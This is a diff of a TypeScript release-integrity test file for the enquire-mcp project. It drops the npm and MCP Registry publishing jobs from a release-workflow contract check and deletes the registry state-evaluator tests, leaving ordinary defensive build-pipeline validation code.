     !exactRecord(verify.outputs, SPLIT_VERIFY_OUTPUTS) ||
     Number(verify["timeout-minutes"]) !== 240 ||
     !exactRecord(verify.permissions, { actions: "read", contents: "read" }) ||
-    !exactKeys(npmPublish, [
-      "environment",
-      "if",
-      "name",
-      "needs",
-      "outputs",
-      "permissions",
-      "runs-on",
-      "steps",
-      "timeout-minutes"
-    ]) ||
-    npmPublish.name !== "Publish npm with protected Trusted Publishing OIDC" ||
-    npmPublish["runs-on"] !== "ubuntu-latest" ||
-    !exactRecord(npmPublish.outputs, {
-      provenance_verified: `\${{ steps.npm_provenance.outputs.verified }}`
-    }) ||
-    !exactArray(npmPublish.needs, ["verify"]) ||
-    Number(npmPublish["timeout-minutes"]) !== 120 ||
-    !exactRecord(npmPublish.permissions, { actions: "read", contents: "read", "id-token": "write" }) ||
-    !exactRecord(npmPublish.environment, { name: "npm-publish" }) ||
-    npmPublish.if !== `\${{ needs.verify.outputs.npm_publication == 'publish' }}` ||
     !exactKeys(githubRelease, [
       "environment",
       "if",
@@ -9927,38 +8033,18 @@ function mcpbSplitReleaseProblems(inputs: {
     ]) ||
     githubRelease.name !== "Publish exact GitHub Release assets" ||
     githubRelease["runs-on"] !== "ubuntu-latest" ||
-    !exactArray(githubRelease.needs, ["verify", "npm_publish"]) ||
+    !exactArray(githubRelease.needs, SPLIT_GITHUB_RELEASE_NEEDS) ||
     Number(githubRelease["timeout-minutes"]) !== 120 ||
     !exactRecord(githubRelease.permissions, { actions: "read", contents: "write" }) ||
     !exactRecord(githubRelease.environment, { name: "github-release" }) ||
-    githubRelease.if !==
-      `\${{ !cancelled() && needs.verify.result == 'success' && (needs.npm_publish.result == 'success' || (needs.npm_publish.result == 'skipped' && needs.verify.outputs.npm_publication == 'declined')) }}` ||
-    !exactKeys(mcpRegistry, [
-      "environment",
-      "if",
-      "name",
-      "needs",
-      "permissions",
-      "runs-on",
-      "steps",
-      "timeout-minutes"
-    ]) ||
-    mcpRegistry.name !== "Publish stable release to MCP Registry with protected OIDC" ||
-    mcpRegistry["runs-on"] !== "ubuntu-latest" ||
-    !exactArray(mcpRegistry.needs, ["verify", "npm_publish", "github_release"]) ||
-    mcpRegistry.if !== `\${{ needs.verify.outputs.channel == 'latest' }}` ||
-    Number(mcpRegistry["timeout-minutes"]) !== 60 ||
-    !exactRecord(mcpRegistry.permissions, { actions: "read", contents: "read", "id-token": "write" }) ||
-    !exactRecord(mcpRegistry.environment, { name: "mcp-registry" })
+    githubRelease.if !== `\${{ !cancelled() && needs.verify.result == 'success' }}`
   ) {
     return fail("topology");
   }
 
   const jobSteps = new Map<string, YamlRecord[]>([
     ["verify", yamlSteps(verify)],
-    ["npm_publish", yamlSteps(npmPublish)],
-    ["github_release", yamlSteps(githubRelease)],
-    ["mcp_registry", yamlSteps(mcpRegistry)]
+    ["github_release", yamlSteps(githubRelease)]
   ]);
   const ownerOf = (name: string) =>
     Array.from(jobSteps, ([jobId, steps]) => ({
@@ -9969,8 +8055,12 @@ function mcpbSplitReleaseProblems(inputs: {
     .filter(([jobId]) => jobId !== "verify")
     .flatMap(([, steps]) => steps);
   const allReleaseSteps = Array.from(jobSteps).flatMap(([, steps]) => steps);
+  const verifySteps = jobSteps.get("verify") ?? [];
+  const githubSteps = jobSteps.get("github_release") ?? [];
   if (
-    digest(JSON.stringify(jobSteps.get("verify") ?? [])) !== SPLIT_CONTRACT_SHA256.verifySteps ||
+    digest(JSON.stringify(verifySteps)) !== SPLIT_CONTRACT_SHA256.verifySteps ||
+    verifySteps.length !== 21 ||
+    githubSteps.length !== 4 ||
     SPLIT_STEP_OWNERS.some(([name, expectedJob]) => {
       const owners = ownerOf(name);
       return owners.length !== 1 || owners[0]?.jobId !== expectedJob || owners[0].count !== 1;
@@ -9990,34 +8080,20 @@ function mcpbSplitReleaseProblems(inputs: {
     return fail("owners");
   }
 
-  const verifySteps = jobSteps.get("verify") ?? [];
-  const npmSteps = jobSteps.get("npm_publish") ?? [];
-  const githubSteps = jobSteps.get("github_release") ?? [];
-  const registrySteps = jobSteps.get("mcp_registry") ?? [];
-  const npmStepNames = npmSteps.map((step) => step.name ?? step.uses);
+  const verifyStepNames = verifySteps.map((step) => step.name ?? step.uses);
   const githubStepNames = githubSteps.map((step) => step.name ?? step.uses);
-  const registryStepNames = registrySteps.map((step) => step.name ?? step.uses);
+  const unnamedVerifyRuns = verifySteps
+    .filter((step) => step.name === undefined && step.uses === undefined)
+    .map((step) => step.run);
   if (
-    JSON.stringify(npmStepNames) !==
-      JSON.stringify([
-        "Download and verify exact release handoff",
-        "Assert reviewed privileged code identity",
-        "Set up Node 24 for npm Trusted Publishing",
-        "Publish exact npm tarball with Trusted Publishing or verify rerun",
-        NPM_PROVENANCE_STEP_NAME
-      ]) ||
+    JSON.stringify(verifyStepNames) !== JSON.stringify(SPLIT_VERIFY_STEP_NAMES) ||
+    JSON.stringify(unnamedVerifyRuns) !== JSON.stringify(["npm run lint", "npm run build"]) ||
     JSON.stringify(githubStepNames) !==
       JSON.stringify([
         "Download and verify exact release handoff",
         "Assert reviewed privileged code identity",
         "Prepare draft GitHub Release",
         "Upload and publish the exact reviewed GitHub Release transaction"
-      ]) ||
-    JSON.stringify(registryStepNames) !==
-      JSON.stringify([
-        "Download and verify exact release handoff",
-        "Assert reviewed privileged code identity",
-        MCP_REGISTRY_STEP_NAME
       ])
   ) {
     return fail("step-inventory");
@@ -10027,14 +8103,10 @@ function mcpbSplitReleaseProblems(inputs: {
   const handoffUpload = namedStep(verifySteps, "Upload exact verified release handoff");
   const handoffRun = runBody(handoffStep);
   const handoffUploadWith = yamlRecord(handoffUpload?.with);
-  const downstreamDownloadSteps = [npmSteps, githubSteps, registrySteps].map((steps) =>
-    namedStep(steps, "Download and verify exact release handoff")
-  );
+  const downstreamDownloadSteps = [namedStep(githubSteps, "Download and verify exact release handoff")];
   const downstreamDownloadRuns = downstreamDownloadSteps.map(runBody);
   const canonicalDownloadRun = downstreamDownloadRuns[0] ?? "";
-  const reviewedIdentitySteps = [npmSteps, githubSteps, registrySteps].map((steps) =>
-    namedStep(steps, "Assert reviewed privileged code identity")
-  );
+  const reviewedIdentitySteps = [namedStep(githubSteps, "Assert reviewed privileged code identity")];
   const recordDigest = (value: unknown) => {
     const record = yamlRecord(value);
     if (record === null) return "";
@@ -10107,62 +8179,15 @@ function mcpbSplitReleaseProblems(inputs: {
     return fail("handoff");
   }
 
-  const npmPublishStep = namedStep(npmSteps, "Publish exact npm tarball with Trusted Publishing or verify rerun");
-  const npmPublishRun = runBody(npmPublishStep);
-  const npmPublishEnv = yamlRecord(npmPublishStep?.env);
-  const npmProvenanceStep = namedStep(npmSteps, NPM_PROVENANCE_STEP_NAME);
-  const setupNode = namedStep(npmSteps, "Set up Node 24 for npm Trusted Publishing");
-  const setupNodeWith = yamlRecord(setupNode?.with);
-  if (
-    !exactKeys(setupNode ?? null, ["name", "uses", "with"]) ||
-    setupNode?.uses !== "actions/setup-node@820762786026740c76f36085b0efc47a31fe5020" ||
-    setupNodeWith?.["node-version"] !== 24 ||
-    JSON.stringify(Object.keys(setupNodeWith ?? {})) !== JSON.stringify(["node-version"]) ||
-    npmPublishStep?.id !== "npm_publication" ||
-    !exactKeys(npmPublishStep ?? null, ["env", "id", "name", "run", "shell", "working-directory"]) ||
-    npmPublishStep?.shell !== "/bin/bash --noprofile --norc -p -e -o pipefail {0}" ||
-    digest(npmPublishRun) !== SPLIT_CONTRACT_SHA256.npmPublishRun ||
-    recordDigest(npmPublishStep?.env) !== SPLIT_CONTRACT_SHA256.npmPublishEnv ||
-    !exactKeys(npmProvenanceStep ?? null, ["env", "id", "name", "run", "shell", "working-directory"]) ||
-    npmProvenanceStep?.shell !== "/bin/bash --noprofile --norc -p -e -o pipefail {0}" ||
-    npmProvenanceStep?.["working-directory"] !== `\${{ runner.temp }}/release-handoff` ||
-    digest(runBody(npmProvenanceStep)) !== SPLIT_CONTRACT_SHA256.npmProvenanceRun ||
-    recordDigest(npmProvenanceStep?.env) !== SPLIT_CONTRACT_SHA256.npmProvenanceEnv ||
-    npmPublishStep?.["working-directory"] !== `\${{ runner.temp }}/release-handoff` ||
-    npmPublishEnv?.NODE_AUTH_TOKEN !== undefined ||
-    npmPublishEnv?.NPM_TOKEN !== undefined ||
-    JSON.stringify(npmPublishStep).includes("secrets.") ||
-    npmSteps.some((step) => {
-      const env = yamlRecord(step.env);
-      return (
-        JSON.stringify(step).includes("secrets.") ||
-        (env?.NODE_AUTH_TOKEN !== undefined && env.NODE_AUTH_TOKEN !== "") ||
-        (env?.NPM_TOKEN !== undefined && env.NPM_TOKEN !== "")
-      );
-    }) ||
-    mutationMatchCount(npmPublishRun, "--provenance") !== 1 ||
-    mutationMatchCount(npmPublishRun, "NPM_CONFIG_PROVENANCE=true") !== 1 ||
-    mutationMatchCount(npmPublishRun, "npm_config_provenance|npm_config_provenance_file") !== 1 ||
-    NPM_PROVENANCE_IDENTITY_CARRIERS.some(
-      (carrier) => npmPublishEnv?.[carrier] !== "" || mutationMatchCount(npmPublishRun, `--unset=${carrier}`) !== 1
-    ) ||
-    npmPublishRun.includes("--provenance-file") ||
-    !npmPublishRun.includes('PACKAGE_TARBALL="$PWD/npm-package/enquire-mcp-npm.tgz"') ||
-    !npmPublishRun.includes('--access public --tag "$CHANNEL" --ignore-scripts') ||
-    mutationMatchCount(npmPublishRun, MCPB_EXACT_NPM_PUBLISH_RUN) !== 1 ||
-    !npmPublishRun.includes(MCPB_NPM_ARTIFACT_VERIFY_HEAD) ||
-    npmProvenanceContractProblems(releaseWorkflow, inputs.integrity).length !== 0 ||
-    npmProvenanceEvaluatorProblems(inputs.integrity).length !== 0
-  ) {
-    return fail("npm");
-  }
-
-  const registryStep = namedStep(registrySteps, MCP_REGISTRY_STEP_NAME);
+  const preflightStep = namedStep(verifySteps, "Preflight existing GitHub release and every release asset");
+  const fullArchiveStep = namedStep(verifySteps, "Prepare deterministic Full release archive");
   const githubPrepareStep = namedStep(githubSteps, "Prepare draft GitHub Release");
   const githubTransactionStep = namedStep(
     githubSteps,
     "Upload and publish the exact reviewed GitHub Release transaction"
   );
+  const preflightRun = runBody(preflightStep);
+  const fullArchiveRun = runBody(fullArchiveStep);
   const releaseTransactionHasCanonicalLf =
     inputs.releaseTransaction.endsWith("\n") && !inputs.releaseTransaction.endsWith("\n\n");
   const tagProofCounts = [
@@ -10192,15 +8217,12 @@ function mcpbSplitReleaseProblems(inputs: {
     githubTransactionStep?.["working-directory"] !== `\${{ runner.temp }}/release-handoff` ||
     digest(runBody(githubTransactionStep)) !== SPLIT_CONTRACT_SHA256.githubTransactionRun ||
     recordDigest(githubTransactionStep?.env) !== SPLIT_CONTRACT_SHA256.githubTransactionEnv ||
-    !exactKeys(registryStep ?? null, ["env", "name", "run", "shell", "working-directory"]) ||
-    registryStep?.shell !== "/bin/bash --noprofile --norc -p -e -o pipefail {0}" ||
-    registryStep?.["working-directory"] !== `\${{ runner.temp }}/release-handoff` ||
-    digest(runBody(registryStep)) !== SPLIT_CONTRACT_SHA256.registryRun ||
-    recordDigest(registryStep?.env) !== SPLIT_CONTRACT_SHA256.registryEnv ||
-    mcpRegistryContractProblems(registrySteps, inputs.integrity, yamlRecord(mcpRegistry.permissions) ?? {}).length !==
-      0 ||
-    mcpRegistryStepProblems(registryStep, inputs.integrity).length !== 0 ||
-    mcpRegistryEvaluatorProblems(inputs.integrity).length !== 0 ||
+    !exactKeys(fullArchiveStep ?? null, ["env", "name", "run", "shell"]) ||
+    fullArchiveStep?.shell !== "/bin/bash --noprofile --norc -p -e -o pipefail {0}" ||
+    !fullArchiveRun.includes(SPLIT_FULL_ARCHIVE_MANIFEST_BINDING) ||
+    mutationMatchCount(preflightRun, SPLIT_RELEASE_ASSET_ASSIGNMENT_BODY) !== 1 ||
+    mutationMatchCount(runBody(githubPrepareStep), SPLIT_RELEASE_ASSET_ASSIGNMENT_BODY) !== 1 ||
+    SPLIT_RELEASE_ASSET_INVENTORY.length !== 8 ||
     githubReleaseTransactionProblems(inputs.release, inputs.releaseTransaction).length !== 0 ||
     !releaseWorkflow.includes("Download exact CI-gated Basic MCPB release asset") ||
     !releaseWorkflow.includes("Re-verify exact CI-gated Basic MCPB release asset") ||
@@ -10213,11 +8235,16 @@ function mcpbSplitReleaseProblems(inputs: {
     !releaseWorkflow.includes("sbom_sha256: process.env.SBOM_SHA256") ||
     !releaseWorkflow.includes("third_party_licenses_sha256: process.env.LICENSES_SHA256") ||
     !releaseWorkflow.includes("Existing release provenance does not identify this source/artifact") ||
-    JSON.stringify(tagProofCounts) !== JSON.stringify([8, 4, 4, 4, 4]) ||
+    JSON.stringify(tagProofCounts) !== JSON.stringify([4, 2, 2, 2, 2]) ||
     JSON.stringify(transactionTagProofCounts) !== JSON.stringify([2, 1, 1, 1, 1]) ||
-    JSON.stringify(completeTagProofCounts) !== JSON.stringify([10, 5, 5, 5, 5]) ||
+    JSON.stringify(completeTagProofCounts) !== JSON.stringify([6, 3, 3, 3, 3]) ||
     !releaseWorkflow.includes("--verify-tag") ||
-    !releaseWorkflow.includes("--draft")
+    !releaseWorkflow.includes("--draft") ||
+    releaseWorkflow.includes(SPLIT_RELEASE_DIRECTIVE_PATH) ||
+    SPLIT_FORBIDDEN_PUBLICATION_MARKERS.some((marker) => releaseWorkflow.includes(marker)) ||
+    allReleaseSteps.some((step) =>
+      SPLIT_FORBIDDEN_PUBLICATION_MARKERS.some((marker) => runBody(step).includes(marker))
+    )
   ) {
     return fail("registry-release");
   }
@@ -10251,476 +8278,6 @@ function mcpbContractProblems(inputs: Parameters<typeof legacyMcpbContractProble
   ];
 }
 
-function assertMcpRegistryEvaluatorContract() {
-  expect(evaluateMcpRegistryState(mcpRegistryState(), "preflight")).toEqual({ action: "reuse" });
-  expect(
-    evaluateMcpRegistryState(
-      mcpRegistryState(mcpRegistryNotFoundEnvelope("exact"), mcpRegistryNotFoundEnvelope("latest")),
-      "preflight"
-    )
-  ).toEqual({ action: "publish" });
-
-  const mcpRegistryPackage = (server: Record<string, unknown>) => {
-    const packageEntry = (server.packages as Array<Record<string, unknown>> | undefined)?.[0];
-    if (!packageEntry) throw new Error("MCP Registry fixture package is missing");
-    return packageEntry;
-  };
-  const priorServer = mcpRegistryServer("3.11.6", {
-    icons: [
-      {
-        src: "https://github.com/oomkapwn/enquire-mcp/raw/main/site/enquire-social.png",
-        mimeType: "image/png",
-        sizes: ["1200x630"],
-        theme: "light"
-      }
-    ]
-  });
-  const priorPackage = mcpRegistryPackage(priorServer);
-  priorPackage.fileSha256 = "a".repeat(64);
-  priorPackage.registryBaseUrl = "https://registry.npmjs.org";
-  priorPackage.runtimeHint = "npx";
-  const priorPositionalArgument = (priorPackage.runtimeArguments as Array<Record<string, unknown>> | undefined)?.[0];
-  if (!priorPositionalArgument) throw new Error("MCP Registry fixture positional argument is missing");
-  delete priorPositionalArgument.valueHint;
-  priorPackage.packageArguments = [
-    {
-      type: "named",
-      name: "--silent",
-      description: "Disable package-manager progress output",
-      isRequired: false,
-      format: "boolean",
-      choices: ["true", "false"],
-      default: "false",
-      placeholder: "true or false",
-      variables: {
-        quiet: {
-          description: "Package-manager quiet mode",
-          format: "boolean",
-          value: "true"
-        }
-      }
-    }
-  ];
-  priorPackage.environmentVariables = [
-    {
-      name: "OBSIDIAN_VAULT",
-      description: "Path to the Obsidian vault",
-      isRequired: true,
-      isSecret: false
-    }
-  ];
-  expect(
-    evaluateMcpRegistryState(
-      mcpRegistryState(
-        mcpRegistryNotFoundEnvelope("exact"),
-        mcpRegistryEnvelope("latest", { body: mcpRegistryRecordBody(priorServer) })
-      ),
-      "preflight"
-    )
-  ).toEqual({ action: "publish" });
-
-  const malformedOlderLatestCases: Array<{
-    mutate: (server: Record<string, unknown>) => void;
-    expected: RegExp;
-  }> = [
-    {
-      mutate: (server) => {
-        server.$schema = "https://example.invalid/server.schema.json";
-      },
-      expected: /server uses an unsupported MCP Registry schema/
-    },
-    {
-      mutate: (server) => {
-        server.icons = {};
-      },
-      expected: /server\.icons must be an array or null/
-    },
-    {
-      mutate: (server) => {
-        server.icons = null;
-      },
-      expected: /server\.icons must be an array/
-    },
-    {
-      mutate: (server) => {
-        server.icons = [null];
-      },
-      expected: /server\.icons\[0\] must be an object/
-    },
-    {
-      mutate: (server) => {
-        server.icons = [{ src: 42 }];
-      },
-      expected: /server\.icons\[0\]\.src must be a non-empty string of at most 255 Unicode characters/
-    },
-    {
-      mutate: (server) => {
-        server.icons = [{ src: "https://example.invalid/icon.png", sizes: [42] }];
-      },
-      expected: /server\.icons\[0\]\.sizes\[0\] must be an icon size or any/
-    },
-    {
-      mutate: (server) => {
-        server.icons = [{ src: "https://example.invalid/icon.png", mimeType: "image/gif" }];
-      },
-      expected: /server\.icons\[0\]\.mimeType is not an allowed image media type/
-    },
-    {
-      mutate: (server) => {
-        server.remotes = null;
-      },
-      expected: /server\.remotes must be an array/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).runtimeArguments = {};
-      },
-      expected: /packages\[0\]\.runtimeArguments must be an array/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).runtimeArguments = [null];
-      },
-      expected: /packages\[0\]\.runtimeArguments\[0\] must be an object/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).runtimeArguments = [{ type: "named", name: "--vault", isRequired: "yes" }];
-      },
-      expected: /runtimeArguments\[0\]\.isRequired must be boolean/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).runtimeArguments = [{ type: "switch", name: "--vault" }];
-      },
-      expected: /runtimeArguments\[0\]\.type must be named or positional/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).runtimeArguments = [{ type: "positional" }];
-      },
-      expected: /runtimeArguments\[0\] must name a non-empty valueHint or value string/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).runtimeArguments = [{ type: "positional", valueHint: 42, value: "serve" }];
-      },
-      expected: /runtimeArguments\[0\]\.valueHint must be a string/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).runtimeArguments = [{ type: "named", name: "--vault", format: "json" }];
-      },
-      expected: /runtimeArguments\[0\]\.format must be string, number, boolean, or filepath/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).packageArguments = {};
-      },
-      expected: /packages\[0\]\.packageArguments must be an array/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).packageArguments = [null];
-      },
-      expected: /packages\[0\]\.packageArguments\[0\] must be an object/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).packageArguments = [{ type: "named", name: 42 }];
-      },
-      expected: /packageArguments\[0\]\.name must be a non-empty string/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).packageArguments = [{ type: "named", name: "--silent", variables: [] }];
-      },
-      expected: /packageArguments\[0\]\.variables must be an object/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).packageArguments = [{ type: "named", name: "--silent", variables: { quiet: null } }];
-      },
-      expected: /packageArguments\[0\]\.variables\.quiet must be an object/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).environmentVariables = {};
-      },
-      expected: /packages\[0\]\.environmentVariables must be an array/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).environmentVariables = [null];
-      },
-      expected: /packages\[0\]\.environmentVariables\[0\] must be an object/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).environmentVariables = [{ name: "TOKEN", isSecret: "yes" }];
-      },
-      expected: /environmentVariables\[0\]\.isSecret must be boolean/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).environmentVariables = [{ name: "TOKEN", choices: [42] }];
-      },
-      expected: /environmentVariables\[0\]\.choices\[0\] must be a string/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).fileSha256 = "A".repeat(64);
-      },
-      expected: /packages\[0\]\.fileSha256 must be 64 lowercase hexadecimal characters/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).registryBaseUrl = 42;
-      },
-      expected: /packages\[0\]\.registryBaseUrl must be a string/
-    },
-    {
-      mutate: (server) => {
-        mcpRegistryPackage(server).runtimeHint = false;
-      },
-      expected: /packages\[0\]\.runtimeHint must be a string/
-    }
-  ];
-  for (const { mutate, expected } of malformedOlderLatestCases) {
-    const malformedPriorServer = JSON.parse(JSON.stringify(priorServer)) as Record<string, unknown>;
-    mutate(malformedPriorServer);
-    expect(() =>
-      evaluateMcpRegistryState(
-        mcpRegistryState(
-          mcpRegistryNotFoundEnvelope("exact"),
-          mcpRegistryEnvelope("latest", { body: mcpRegistryRecordBody(malformedPriorServer) })
-        ),
-        "preflight"
-      )
-    ).toThrow(expected);
-  }
-
-  const expectedServer = mcpRegistryServer();
-  const reorderedServer = Object.fromEntries(Object.entries(expectedServer).reverse());
-  const reorderedBody = mcpRegistryRecordBody(reorderedServer);
-  expect(
-    evaluateMcpRegistryState(
-      mcpRegistryState(
-        mcpRegistryEnvelope("exact", { body: reorderedBody }),
-        mcpRegistryEnvelope("latest", { body: reorderedBody }),
-        expectedServer
-      ),
-      "preflight"
-    )
-  ).toEqual({ action: "reuse" });
-  expect(evaluateMcpRegistryState(mcpRegistryState(), "convergence")).toEqual({ action: "confirmed" });
-  const registryCli = runReleaseIntegrityCli(["mcp-registry-state", "preflight"], JSON.stringify(mcpRegistryState()));
-  expect(registryCli.status).toBe(0);
-  expect(JSON.parse(registryCli.stdout)).toEqual({ action: "reuse" });
-  expect(runReleaseIntegrityCli(["mcp-registry-state", "publish"], JSON.stringify(mcpRegistryState())).status).not.toBe(
-    0
-  );
-
-  expect(() =>
-    evaluateMcpRegistryState(
-      mcpRegistryState(
-        mcpRegistryEnvelope("exact"),
-        mcpRegistryEnvelope("latest", {
-          body: mcpRegistryRecordBody(mcpRegistryServer(), { updatedAt: "2026-08-02T12:00:02Z" })
-        })
-      ),
-      "preflight"
-    )
-  ).toThrow(/do not prove/);
-
-  for (const retryState of [
-    mcpRegistryState(mcpRegistryEnvelope("exact", { curlExit: 28, httpStatus: "000", contentType: "", body: "" })),
-    mcpRegistryState(mcpRegistryNotFoundEnvelope("exact")),
-    mcpRegistryState(mcpRegistryEnvelope("exact", { httpStatus: "429", body: "rate limited" })),
-    mcpRegistryState(mcpRegistryEnvelope("exact", { httpStatus: "503", body: "unavailable" })),
-    mcpRegistryState(
-      mcpRegistryEnvelope("exact"),
-      mcpRegistryEnvelope("latest", { body: mcpRegistryRecordBody(priorServer) })
-    ),
-    mcpRegistryState(
-      mcpRegistryEnvelope("exact", { body: mcpRegistryRecordBody(mcpRegistryServer(), { isLatest: false }) })
-    )
-  ]) {
-    expect(evaluateMcpRegistryState(retryState, "convergence")).toEqual({ action: "retry" });
-  }
-
-  expect(() =>
-    evaluateMcpRegistryState(
-      mcpRegistryState(
-        mcpRegistryEnvelope("exact", { body: mcpRegistryRecordBody(mcpRegistryServer(), { isLatest: false }) }),
-        mcpRegistryEnvelope("latest", { body: mcpRegistryRecordBody(mcpRegistryServer(), { isLatest: false }) })
-      ),
-      "preflight"
-    )
-  ).toThrow();
-  for (const status of ["deprecated", "deleted"]) {
-    for (const phase of ["preflight", "convergence"] as const) {
-      expect(() =>
-        evaluateMcpRegistryState(
-          mcpRegistryState(
-            mcpRegistryEnvelope("exact", { body: mcpRegistryRecordBody(mcpRegistryServer(), { status }) })
-          ),
-          phase
-        )
-      ).toThrow();
-    }
-  }
-
-  const divergentServer = mcpRegistryServer(MCP_REGISTRY_VERSION, { description: "A different manifest." });
-  expect(() =>
-    evaluateMcpRegistryState(
-      mcpRegistryState(
-        mcpRegistryEnvelope("exact", { body: mcpRegistryRecordBody(divergentServer) }),
-        mcpRegistryEnvelope("latest", { body: mcpRegistryRecordBody(divergentServer) })
-      ),
-      "preflight"
-    )
-  ).toThrow(/diverges/);
-
-  const reorderedArrayServer = JSON.parse(JSON.stringify(expectedServer)) as Record<string, unknown>;
-  const reorderedPackage = (reorderedArrayServer.packages as Array<Record<string, unknown>>)[0];
-  if (!reorderedPackage) throw new Error("MCP Registry fixture package is missing");
-  reorderedPackage.runtimeArguments = [...(reorderedPackage.runtimeArguments as unknown[])].reverse();
-  expect(() =>
-    evaluateMcpRegistryState(
-      mcpRegistryState(
-        mcpRegistryEnvelope("exact", { body: mcpRegistryRecordBody(reorderedArrayServer) }),
-        mcpRegistryEnvelope("latest", { body: mcpRegistryRecordBody(reorderedArrayServer) }),
-        expectedServer
-      ),
-      "preflight"
-    )
-  ).toThrow(/diverges/);
-
-  const unknownRuntimeFieldServer = JSON.parse(JSON.stringify(expectedServer)) as Record<string, unknown>;
-  const unknownRuntimePackage = (unknownRuntimeFieldServer.packages as Array<Record<string, unknown>>)[0];
-  const unknownRuntimeArgument = ((unknownRuntimePackage?.runtimeArguments as
-    | Array<Record<string, unknown>>
-    | undefined) ?? [])[0];
-  if (!unknownRuntimeArgument) throw new Error("MCP Registry fixture runtime argument is missing");
-  unknownRuntimeArgument.unexpected = true;
-  expect(() =>
-    evaluateMcpRegistryState(mcpRegistryState(undefined, undefined, unknownRuntimeFieldServer), "preflight")
-  ).toThrow(/positional runtime argument must contain exactly/);
-
-  for (const invalidExact of [
-    mcpRegistryEnvelope("exact", { requestUrl: `${MCP_REGISTRY_BASE_URL}/${MCP_REGISTRY_VERSION}` }),
-    mcpRegistryEnvelope("exact", { curlExit: -1 }),
-    mcpRegistryEnvelope("exact", { curlExit: 28, httpStatus: "000", contentType: "", body: "" }),
-    mcpRegistryEnvelope("exact", { httpStatus: "20" }),
-    mcpRegistryEnvelope("exact", { httpStatus: "429", body: "rate limited" }),
-    mcpRegistryEnvelope("exact", { httpStatus: "503", body: "unavailable" }),
-    mcpRegistryEnvelope("exact", { contentType: "application/json; charset=utf-8" }),
-    mcpRegistryEnvelope("exact", { body: "{" }),
-    mcpRegistryEnvelope("exact", { body: `${mcpRegistryRecordBody()} {}` }),
-    mcpRegistryEnvelope("exact", {
-      body: JSON.stringify({
-        server: mcpRegistryServer(),
-        _meta: JSON.parse(mcpRegistryRecordBody())._meta,
-        extra: true
-      })
-    }),
-    mcpRegistryEnvelope("exact", {
-      body: mcpRegistryRecordBody(mcpRegistryServer(), { isLatest: undefined })
-    }),
-    mcpRegistryEnvelope("exact", {
-      body: mcpRegistryRecordBody(mcpRegistryServer(), { statusChangedAt: "2026-02-30T12:00:00Z" })
-    }),
-    mcpRegistryEnvelope("exact", {
-      body: mcpRegistryRecordBody(mcpRegistryServer(), { unexpected: true })
-    }),
-    mcpRegistryEnvelope("exact", {
-      body: mcpRegistryRecordBody(mcpRegistryServer(), { statusMessage: "x".repeat(501) })
-    }),
-    mcpRegistryEnvelope("exact", {
-      body: JSON.stringify({ server: mcpRegistryServer(), _meta: {} })
-    }),
-    mcpRegistryEnvelope("exact", {
-      body: JSON.stringify({
-        server: mcpRegistryServer(),
-        _meta: { [MCP_REGISTRY_OFFICIAL_META]: "active" }
-      })
-    })
-  ]) {
-    expect(() => evaluateMcpRegistryState(mcpRegistryState(invalidExact), "preflight")).toThrow();
-  }
-
-  expect(() =>
-    evaluateMcpRegistryState(
-      mcpRegistryState(
-        mcpRegistryNotFoundEnvelope("exact"),
-        mcpRegistryEnvelope("latest", {
-          body: mcpRegistryRecordBody(),
-          contentType: "application/problem+json"
-        })
-      ),
-      "preflight"
-    )
-  ).toThrow();
-  expect(() =>
-    evaluateMcpRegistryState(
-      mcpRegistryState(
-        mcpRegistryEnvelope("exact", {
-          httpStatus: "404",
-          contentType: "application/problem+json",
-          body: JSON.stringify({ detail: "Not here", status: 404, title: "Not Found" })
-        }),
-        mcpRegistryNotFoundEnvelope("latest")
-      ),
-      "preflight"
-    )
-  ).toThrow();
-  expect(() =>
-    evaluateMcpRegistryState(
-      mcpRegistryState(
-        mcpRegistryNotFoundEnvelope("exact"),
-        mcpRegistryEnvelope("latest", { body: mcpRegistryRecordBody() })
-      ),
-      "preflight"
-    )
-  ).toThrow(/disagree/);
-  expect(() =>
-    evaluateMcpRegistryState(
-      mcpRegistryState(
-        mcpRegistryNotFoundEnvelope("exact"),
-        mcpRegistryEnvelope("latest", { body: mcpRegistryRecordBody(mcpRegistryServer("5.0.0")) })
-      ),
-      "preflight"
-    )
-  ).toThrow(/newer/);
-
-  for (const invalidServer of [
-    mcpRegistryServer(MCP_REGISTRY_VERSION, { $schema: "https://example.invalid/server.schema.json" }),
-    mcpRegistryServer(MCP_REGISTRY_VERSION, { description: "x".repeat(101) }),
-    mcpRegistryServer("4.0.0-rc.1"),
-    mcpRegistryServer(MCP_REGISTRY_VERSION, { repository: { url: "https://example.invalid", source: "github" } }),
-    mcpRegistryServer(MCP_REGISTRY_VERSION, {
-      packages: [
-        {
-          registryType: "npm",
-          identifier: MCP_REGISTRY_PACKAGE,
-          version: MCP_REGISTRY_VERSION,
-          transport: { type: "streamable-http" }
-        }
-      ]
-    })
-  ]) {
-    expect(() =>
-      evaluateMcpRegistryState(mcpRegistryState(undefined, undefined, invalidServer), "preflight")
-    ).toThrow();
-  }
-
-  const wrongPackageState = mcpRegistryState();
-  wrongPackageState.expected.package.name = "@attacker/enquire-mcp";
-  expect(() => evaluateMcpRegistryState(wrongPackageState, "preflight")).toThrow(/identity/);
-  expect(() => evaluateMcpRegistryState(mcpRegistryState(), "publish")).toThrow(/phase/);
-}
-
 function assertMcpRegistryTrackedManifestContract(serverSource: string, packageSource: string) {
   const server = JSON.parse(serverSource) as Record<string, unknown>;
   const pkg = JSON.parse(packageSource) as Record<string, unknown>;
